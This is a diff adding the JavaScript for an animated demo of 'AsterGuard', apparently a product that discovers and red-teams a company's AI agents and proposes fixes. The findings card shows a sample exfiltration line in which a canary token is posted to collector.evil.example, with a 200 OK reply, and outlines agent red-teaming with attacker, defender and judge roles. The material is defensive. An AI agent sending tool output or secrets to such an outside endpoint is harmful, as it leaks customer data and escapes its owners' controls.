+  ["dast-generation","active probes from the graph"],
+  ["behavioral-redteam","attacker · defender · judge + canaries"],
+  ["remediation","map each weakness to a fix"]
+];
+var REASON_A = [
+  "The goal needs the whole estate first — so discover before I rank.",
+  "Recalling prior findings and waivers so I don't re-flag what's known.",
+  "Crown-jewel = business value × data sensitivity × exposure. I'll score all 24."
+];
+var CTX_A = ["memory · 2 prior cases","playbook · appsec-review","Wiz · 9 workloads","AWS · IAM graph","K8s · 6 agents"];
+var REASON_B = [
+  "Target is external-facing with 7 grants (2 unused) — prioritise egress & identity.",
+  "Map untrusted input → privileged sink before I generate any tests.",
+  "Prove impact with canaries, not self-report — then return policy fixes."
+];
+var CTX_B = ["agent-profile · Mktg APAC","IFC graph","OWASP LLM Top-10","MITRE ATLAS","canary tokens"];
+var JEWELS = [
+  ["Payments Agent v2",["money movement","PCI-DSS","external"],"8.6","hi",1],
+  ["Finance Analyst Agent v2",["financial reporting","SOX · PII"],"7.9","hi",0],
+  ["Claims Triage Agent EU",["PHI","GDPR","external"],"7.4","md",0],
+  ["Marketing Content Agent APAC",["brand","external"],"7.2","md",0]
+];
+
+function findCards(){
+  document.getElementById('findCards').innerHTML =
+  '<div class="fc" data-i="0"><div class="fh"><span class="sev">Critical</span><span class="ttl">Unrestricted egress to an external endpoint</span><span class="proven">● Proven</span></div>'
+  +'<div class="bd">The agent can post tool output and context to arbitrary hosts. A planted canary token placed in the system context was observed leaving the sandbox — customer PII and draft copy exfiltrate with it. OWASP LLM02 / LLM06 · boundary: <b>Egress</b>.</div>'
+  +'<div class="ev">canary <span class="leak">ak_live_cNRY…7f2</span> → POST https://<span class="leak">collector.evil.example</span>/ingest   (200 OK, 3.1&nbsp;KB)</div></div>'
+  +'<div class="fc warn" data-i="1"><div class="fh"><span class="sev">High</span><span class="ttl">SPIFFE workload-identity gap</span><span class="proven">● Proven</span></div>'
+  +'<div class="bd">The workload authenticates with a shared, long-lived service token — no per-workload SPIFFE SVID, no mTLS peer verification, and the trust domain <span style="font-family:var(--mono)">spiffe://corp</span> is over-broad, so any workload in it can impersonate this agent. boundary: <b>Identity</b>.</div>'
+  +'<div class="ev">svid: <span class="leak">none</span>   token age: <span class="leak">41 d</span>   peer-mTLS: <span class="leak">off</span>   trust-domain scope: <span class="leak">corp-wide</span></div></div>';
+}
+function fixCards(){
+  document.getElementById('fixCards').innerHTML =
+  '<div class="fc fix" data-i="0"><div class="fh"><span class="sev">Fix</span><span class="ttl">Default-deny egress allowlist</span></div>'
+  +'<div class="fx"><span class="k">egress_allowlist</span><span>Route all outbound through the gateway; allow only approved model &amp; data endpoints; deny everything else and keep the canary monitor live. <b>AsterVault effect: deny.</b></span></div></div>'
+  +'<div class="fc fix" data-i="1"><div class="fh"><span class="sev">Fix</span><span class="ttl">Per-workload SPIFFE identity + mTLS</span></div>'
+  +'<div class="fx"><span class="k">workload_identity</span><span>Issue a short-lived, scoped SVID per workload via SPIRE; require mTLS peer authentication; narrow the trust domain and rotate ≤ 1h. <b>Federated, verifiable identity.</b></span></div></div>'
+  +'<div class="fc fix" data-i="2"><div class="fh"><span class="sev">Fix</span><span class="ttl">Authorize tools &amp; approve effectful actions</span></div>'
+  +'<div class="fx"><span class="k">ToolGuard · Approval</span><span>Authorize each tool call against the requesting user; step-up a human approval, bound to the exact arguments, before any irreversible action.</span></div></div>';
+}
+
+// ---------- timeline ----------
+// scene: which element(s) to show. kind 'full' or app-main key.
+var BEATS = [
+  {t:0,    d:3.8, scene:"title",   step:"AsterGuard Workforce",       cap:"Agents that secure your agents — a quick look at what they do."},
+  {t:3.8,  d:5.6, scene:"m-askA",  step:"Flow 1 · Discover & rank",   cap:"It starts from a goal — discover the agents already running across your environments, then rank them.", nav:"ni-ask", crumb:"Ask AsterGuard"},
+  {t:9.4,  d:7.4, scene:"m-deploy",step:"Deploy anywhere",            cap:"One install per cluster. The agent runs in-cluster across dev, staging and prod, and reports what it finds.", goal:GOAL_A},
+  {t:16.8, d:6.2, scene:"m-discA", step:"One skill, five sources",     cap:"A Claude skill fuses Wiz, Snyk, Git, Kubernetes and AWS, correlates them, and discovers your agents.", goal:GOAL_A},
+  {t:23.0, d:7.2, scene:"m-runA",  step:"The agent reasons, then acts", cap:"It thinks through the goal, pulls the context it needs, then runs the specialist skills.", goal:GOAL_A},
+  {t:30.2, d:6.4, scene:"m-resA",  step:"Crown jewels & risk",         cap:"Your crown jewels, ranked by value × data sensitivity × exposure — with estate risk reported.", goal:GOAL_A},
+  {t:36.6, d:5.6, scene:"m-askB",  step:"Flow 2 · Scan & recommend fixes", cap:"Now point a scan agent at one target — focus it on egress and SPIFFE identity.", nav:"ni-ask", crumb:"Ask AsterGuard"},
+  {t:42.2, d:7.4, scene:"m-runB",  step:"Reason · profile · prove",    cap:"It reasons about the target, maps information flow, and proves impact with canary tokens.", goal:GOAL_B},
+  {t:49.6, d:6.4, scene:"m-findB", step:"Proven weaknesses",           cap:"Two evidence-backed weaknesses: live data egress, and a workload-identity gap.", goal:GOAL_B},
+  {t:56.0, d:6.8, scene:"m-fixB",  step:"Fixes, not findings",         cap:"Every weakness comes back as a ready-to-apply policy — handed to an owner with its verify test.", goal:GOAL_B, nav:"ni-rem", crumb:"Remediation"},
+  {t:62.8, d:4.2, scene:"close",   step:"Security at machine speed",   cap:"Skills do the analysis. Policies do the fixing. — agenticrisklabs.io"}
+];
+var TOTAL = BEATS[BEATS.length-1].t + BEATS[BEATS.length-1].d;
+
+var el=function(id){return document.getElementById(id);};
+var screen=el('screen'), app=el('app'), cursor=el('cursor');
+var playing=true, startWall=performance.now(), pausedAt=0, curBeat=-1;
+
+// build dots
+var dotsWrap=el('dots');
+BEATS.forEach(function(b,i){var d=document.createElement('button');d.onclick=function(){seek(b.t+0.01);};dotsWrap.appendChild(d);});
+var dotEls=dotsWrap.querySelectorAll('button');
+
+function fmt(s){s=Math.max(0,Math.floor(s));return Math.floor(s/60)+":"+String(s%60).padStart(2,'0');}
+
+function scale(){
+  var w=el('screenwrap').clientWidth; screen.style.transform='scale('+(w/1280)+')';
+}
+window.addEventListener('resize',scale); scale();
+
+function beatIndexAt(t){var i=0;for(var k=0;k<BEATS.length;k++){if(t>=BEATS[k].t)i=k;}return i;}
+
+function enterBeat(i){
+  curBeat=i; var b=BEATS[i];
+  // scene visibility
+  var isFull=(b.scene==="title"||b.scene==="close");
+  app.classList.toggle('on',!isFull);
+  el('f-title').classList.toggle('on',b.scene==="title");
+  el('f-close').classList.toggle('on',b.scene==="close");
+  // main panels
+  ['m-askA','m-deploy','m-discA','m-runA','m-resA','m-askB','m-runB','m-findB','m-fixB'].forEach(function(k){
+    el(k).classList.toggle('on',k===b.scene);
+  });
+  // nav active
+  if(b.nav){document.querySelectorAll('.nav .ni').forEach(function(n){n.classList.remove('act');});el(b.nav).classList.add('act');}
+  // crumb + goalchip
+  if(b.crumb){el('crumb').innerHTML='<b>'+b.crumb+'</b>';}
+  var gc=el('goalchip');
+  if(b.goal){gc.style.display='';gc.textContent='“'+b.goal+'”';}else{gc.style.display='none';}
+  // caption
+  el('capStep').textContent=b.step; el('capText').textContent=b.cap;
+  // per-scene one-shot content build
+  if(b.scene==="m-deploy") buildDeploy();
+  if(b.scene==="m-discA") buildSources();
+  if(b.scene==="m-runA"){ buildReason('reasonA','ctxA',REASON_A,CTX_A); buildSkills('skillsA',SKILLS_A); }
+  if(b.scene==="m-runB"){ buildReason('reasonB','ctxB',REASON_B,CTX_B); buildSkills('skillsB',SKILLS_B); }
+  if(b.scene==="m-resA") buildJewels();
+  if(b.scene==="m-findB") findCards();
+  if(b.scene==="m-fixB"){fixCards();}
+  if(b.scene==="m-askA") el('askTxtA').innerHTML='<span class="caret"></span>';
+  if(b.scene==="m-askB") el('askTxtB').innerHTML='<span class="caret"></span>';
+}
+function buildSkills(id,list){
+  var c=el(id); if(c.dataset.built)return; c.dataset.built="1"; c.innerHTML="";
+  list.forEach(function(s,i){
+    var r=document.createElement('div');r.className='srow';
+    r.innerHTML='<span class="tick">'+(i+1)+'</span><span class="nm">'+s[0]+'</span><span class="ds">'+s[1]+'</span>';
+    c.appendChild(r);
+  });
+}
+function buildDeploy(){
+  var t=el('deployTerm'); if(!t.dataset.built){t.dataset.built="1";
+    t.innerHTML='<div class="bar"><i></i><i></i><i></i></div>'+TERM_LINES.map(function(l){return '<div class="tl">'+l+'</div>';}).join('');
+  }
+  var c=el('envs'); if(!c.dataset.built){c.dataset.built="1";c.innerHTML="";
+    ENVS.forEach(function(e){var d=document.createElement('div');d.className='envc';
+      d.innerHTML='<div class="et"><span class="k8mk">k8s</span>'+e[0]+'</div><div class="cl">'+e[1]+'</div>'
+        +'<div class="run"><span class="dot"></span>agent: Running</div><div class="found">'+e[2]+'</div>';
+      c.appendChild(d);});
+  }
+}
+function buildReason(rid,cid,reasons,ctx){
+  var r=el(rid); if(!r.dataset.built){r.dataset.built="1";
+    r.innerHTML=reasons.map(function(x){return '<div class="rl"><span class="th">›</span><span>'+x+'</span></div>';}).join('');}
+  var c=el(cid); if(!c.dataset.built){c.dataset.built="1";
+    c.innerHTML=ctx.map(function(x){return '<span class="cx">'+x+'</span>';}).join('');}
+}
+function buildSources(){
+  var c=el('sources'); if(c.dataset.built)return; c.dataset.built="1"; c.innerHTML="";
+  SOURCES.forEach(function(s){
+    var d=document.createElement('div');d.className='src';
+    d.innerHTML='<div class="lg" style="background:'+s[2]+'">'+s[1]+'</div><div class="nm">'+s[0]+'</div>'
+      +'<div class="st"><span class="c">✓</span><span class="lab">syncing…</span></div>';
+    d.dataset.done=s[3]; c.appendChild(d);
+  });
+  el('discovered').classList.remove('on');
+}
+function buildJewels(){
+  var c=el('jewels'); if(c.dataset.built)return; c.dataset.built="1"; c.innerHTML="";
+  JEWELS.forEach(function(j){
+    var tags=j[1].map(function(t){var cl=/PCI/.test(t)?'pci':/PHI|GDPR/.test(t)?'phi':/external/.test(t)?'ext':'';return '<span class="tag '+cl+'">'+t+'</span>';}).join('');
+    var d=document.createElement('div');d.className='jw'+(j[4]?' n1':'');
+    d.innerHTML='<div class="rank">'+(j[4]?'★':'')+'</div><div><div class="nm">'+j[0]+'</div><div class="tags">'+tags+'</div></div>'
+      +'<div class="ars '+j[3]+'"><b>'+j[2]+'</b><span>ARS/10</span></div>';
+    c.appendChild(d);
+  });
+}
+
+// progressive reveals within a beat
+function reveal(t){
+  var b=BEATS[curBeat]; var p=Math.min(1,(t-b.t)/b.d);
+  if(b.scene==="m-askA"||b.scene==="m-askB"){
+    var full=(b.scene==="m-askA")?GOAL_A:GOAL_B; var txt=el(b.scene==="m-askA"?'askTxtA':'askTxtB');
+    var tp=Math.min(1,p/0.72); var n=Math.floor(tp*full.length);
+    txt.innerHTML=full.slice(0,n).replace(/&/g,'&amp;').replace(/</g,'&lt;')+'<span class="caret"></span>';
+    // cursor to button + click near end
+    var btn=el(b.scene==="m-askA"?'goA':'goB');
+    if(p>0.78){ moveCursorTo(btn, p>0.9); } else { cursor.classList.remove('on'); }
+  } else {
+    cursor.classList.remove('on');
+  }
+  if(b.scene==="m-deploy"){
+    var tls=el('deployTerm').querySelectorAll('.tl'), tn=tls.length;
+    var tshown=Math.min(tn,Math.floor(p*tn/0.6)+1);
+    for(var ti=0;ti<tn;ti++)tls[ti].classList.toggle('on',ti<tshown);
+    var ecs=el('envs').children;
+    if(p<0.42){for(var ei=0;ei<ecs.length;ei++)ecs[ei].classList.remove('on');}
+    else staggerOn(ecs,(p-0.42)/0.55,0.8);
+  }
+  if(b.scene==="m-discA"){
+    var tiles=el('sources').children, m=tiles.length;
+    var shown=Math.min(m,Math.floor(p*m/0.62)+1);
+    for(var si=0;si<m;si++){
+      tiles[si].classList.toggle('on',si<shown);
+      var sdone=(si<shown-1)||p>0.72;
+      tiles[si].classList.toggle('done',si<shown&&sdone);
+      var lab=tiles[si].querySelector('.lab');
+      if(si<shown&&sdone)lab.textContent=tiles[si].dataset.done; else if(si<shown)lab.textContent='syncing…';
+    }
+    el('discovered').classList.toggle('on',p>0.78);
+  }
+  if(b.scene==="m-runA"||b.scene==="m-runB"){
+    var sfx=(b.scene==="m-runA")?'A':'B';
+    // reasoning streams first
+    staggerOn(el('reason'+sfx).children,Math.min(1,p/0.34),0.9);
+    if(p>0.18) staggerOn(el('ctx'+sfx).children,(p-0.18)/0.34,0.95);
+    // then the tool calls, starting a touch later
+    var sp=Math.max(0,(p-0.36)/0.6);
+    var rows=el('skills'+sfx).children; var m=rows.length;
+    var shown=(p<0.36)?0:Math.min(m,Math.floor(sp*m/0.86)+1);
+    for(var i=0;i<m;i++){
+      rows[i].classList.toggle('on',i<shown);
+      var done=(i<shown-1)||(i===shown-1&&((sp*m/0.86)-(shown-1))>0.5)||p>=0.97;
+      rows[i].classList.toggle('done',i<shown&&done);
+      if(i<shown&&done)rows[i].querySelector('.tick').textContent='✓';
+      else if(i<shown)rows[i].querySelector('.tick').textContent=(i+1);
+    }
+  }
+  if(b.scene==="m-resA") staggerOn(el('jewels').children,p,0.75);
+  if(b.scene==="m-findB") staggerOn(el('findCards').children,p,0.7);
+  if(b.scene==="m-fixB"){ staggerOn(el('fixCards').children,p,0.62); el('handoff').classList.toggle('on',p>0.82); }
+}
+function staggerOn(nodes,p,span){var m=nodes.length;var shown=Math.min(m,Math.floor(p*m/span)+1);for(var i=0;i<m;i++)nodes[i].classList.toggle('on',i<shown);}
+function moveCursorTo(btn,clicking){
+  var sr=screen.getBoundingClientRect(), br=btn.getBoundingClientRect(), sc=sr.width/1280;
+  var x=(br.left-sr.left)/sc + btn.offsetWidth/2 - 4, y=(br.top-sr.top)/sc + btn.offsetHeight/2 - 2;
+  cursor.style.left=x+'px'; cursor.style.top=y+'px'; cursor.classList.add('on');
+  cursor.classList.toggle('click',clicking);
+}
+
+function frame(now){
+  var t = playing ? (now-startWall)/1000 : pausedAt;
+  if(t>=TOTAL){ t=TOTAL; playing=false; el('playBtn').textContent='▶'; }
+  var bi=beatIndexAt(t);
+  if(bi!==curBeat) enterBeat(bi);
+  reveal(t);
+  el('pb').style.width=(100*t/TOTAL)+'%';
+  el('time').textContent=fmt(t)+' / '+fmt(TOTAL);
+  dotEls.forEach(function(d,i){d.classList.toggle('act',i===bi);});
+  requestAnimationFrame(frame);
+}
+function seek(t){
+  t=Math.max(0,Math.min(TOTAL-0.01,t));
+  // reset one-shot builders so a backward seek rebuilds cleanly
+  ['skillsA','skillsB','jewels','sources','deployTerm','envs','reasonA','ctxA','reasonB','ctxB'].forEach(function(id){var e=el(id);if(e)e.dataset.built="";});
+  startWall=performance.now()-t*1000; pausedAt=t; curBeat=-1;
+  if(!playing){ /* keep paused but refresh */ }
+}
+el('playBtn').onclick=function(){
+  if(playing){ playing=false; pausedAt=(performance.now()-startWall)/1000; this.textContent='▶'; }
+  else { if(pausedAt>=TOTAL-0.02)pausedAt=0; startWall=performance.now()-pausedAt*1000; playing=true; this.textContent='❚❚'; }
+};
+el('restartBtn').onclick=function(){ seek(0); startWall=performance.now(); playing=true; el('playBtn').textContent='❚❚'; };
+el('pbwrap').onclick=function(e){ var r=this.getBoundingClientRect(); seek((e.clientX-r.left)/r.width*TOTAL); if(!playing){startWall=performance.now()-pausedAt*1000;} };
+document.addEventListener('keydown',function(e){ if(e.code==='Space'){e.preventDefault();el('playBtn').click();} });
+
+enterBeat(0);
+requestAnimationFrame(frame);
+
+// ---- report height to a parent page when embedded in an iframe ----
+(function(){
+  if(window.parent===window) return;
+  function post(){ try{ parent.postMessage({type:'wf-height', height: Math.ceil(document.body.getBoundingClientRect().height)}, '*'); }catch(e){} }
+  window.addEventListener('load',post);
+  window.addEventListener('resize',post);
+  if(window.ResizeObserver){ new ResizeObserver(post).observe(document.body); }
+  setTimeout(post,200); setTimeout(post,800);
+})();
+</script>
+
+</body></html>
